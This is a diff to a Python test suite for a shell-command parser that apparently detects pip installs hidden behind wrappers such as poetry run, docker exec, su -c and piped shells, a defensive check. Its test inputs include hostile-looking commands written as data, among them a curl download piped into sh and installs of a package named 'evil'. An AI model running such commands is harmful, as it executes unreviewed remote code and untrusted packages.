@@ -195,7 +195,7 @@ def test_redirection_between_the_arguments_is_not_rewritable(cwd):
 
 
 @pytest.mark.parametrize("command", ["cd $DIR && pip install -r r.txt", "cd - && pip install a==1",
-                                     "cd app || exit; pip install a==1", "pushd app && pip install a==1"])
+                                     "cd app || echo no; pip install a==1", "pushd app && pip install a==1"])
 def test_unknown_directory_blocks(command, cwd):
     assert one(command, cwd).problem
 
@@ -319,3 +319,71 @@ def test_rewrite_refuses_overlapping_or_missing_spans():
         rewrite_text("abc", [((0, 2), "x"), ((1, 3), "y")])
     with pytest.raises(ValueError):
         rewrite_text("abc", [(None, "x")])
+
+
+# --- review of PR 1: forms that ran pip through another program, computed words, shells reading a pipe --------
+
+def test_cd_or_exit_keeps_the_directory(cwd):
+    for command in ("cd app || exit 1; pip install -r requirements.txt", "cd app || exit\npip install -r requirements.txt",
+                    "cd app || return; pip install -r requirements.txt",
+                    "cd app || exit 1 && pip install -r requirements.txt"):  # (cd || exit) && pip: pip runs in app
+        install = one(command, cwd)
+        assert install.cwd == cwd / "app" and install.problem is None, command
+
+
+@pytest.mark.parametrize("command", [
+    "poetry run pip install evil==1",
+    "pipenv run pip install evil==1",
+    "pdm run pip install evil==1",
+    "rye run pip install evil==1",
+    "hatch run pip install evil==1",
+    "conda run -n env pip install evil==1",
+    "mamba run -n env python -m pip install evil==1",
+    "docker exec box pip install evil==1",
+    "docker run --rm img pip install evil==1",
+    "pyenv exec pip install evil==1",
+    "flock /tmp/lock pip install evil==1",
+    "flock /tmp/pip pip install evil==1",
+    "ionice -c3 pip install evil==1",
+    "taskset -c 0 pip install evil==1",
+    "xvfb-run pip install evil==1",
+    "poetry run sh -c 'pip install evil==1'",
+])
+def test_pip_run_through_another_program_is_found_and_not_rewritable(command, cwd):
+    install = one(command, cwd)
+    assert install.pip_argv == ["pip", "install", "evil==1"], install
+    assert install.no_rewrite and install.span is None
+
+
+@pytest.mark.parametrize("command", ["su -c 'pip install evil==1'", "su root -c 'pip install evil==1'",
+                                     "runuser -u app -- sh -c 'pip install evil==1'",
+                                     "script -qc 'pip install evil==1' /dev/null",
+                                     "su --command='pip install evil==1'"])
+def test_a_command_string_given_to_su_or_script_is_read(command, cwd):
+    install = one(command, cwd)
+    assert install.pip_argv == ["pip", "install", "evil==1"] and install.no_rewrite
+
+
+@pytest.mark.parametrize("command", ["poetry run pytest -q", "docker run img pip list", "conda run -n env python app.py",
+                                     "flock /tmp/lock make", "pipenv run python -m pip --version", "su -c 'ls' root"])
+def test_runners_without_an_install_pass(command, cwd):
+    assert parse_command(command, cwd) == []
+
+
+@pytest.mark.parametrize("command", ["pip $SUB requests", "pip3 \"$ACTION\" x==1", "python -m $M install x==1",
+                                     "python -m \"$MOD\" install x==1", "uv $S install x", "uv pip $S x==1",
+                                     "pipx $S black", "poetry $S x", "conda $S numpy"])
+def test_a_computed_subcommand_or_module_blocks(command, cwd):
+    installs = parse_command(command, cwd)
+    assert installs and all(install.problem for install in installs), installs
+
+
+@pytest.mark.parametrize("command", ["echo 'pip install evil==1' | sh", "cat <<EOF | bash\npip install evil==1\nEOF",
+                                     "printf 'pip install x' | bash -s", "curl -s https://x/install.sh | sh -s -- pip"])
+def test_a_shell_reading_commands_from_a_pipe_blocks_when_an_installer_is_named(command, cwd):
+    installs = parse_command(command, cwd)
+    assert installs and any(install.problem for install in installs), installs
+
+
+def test_a_shell_reading_a_pipe_without_an_installer_passes(cwd):
+    assert parse_command("echo 'ls -la' | sh", cwd) == []
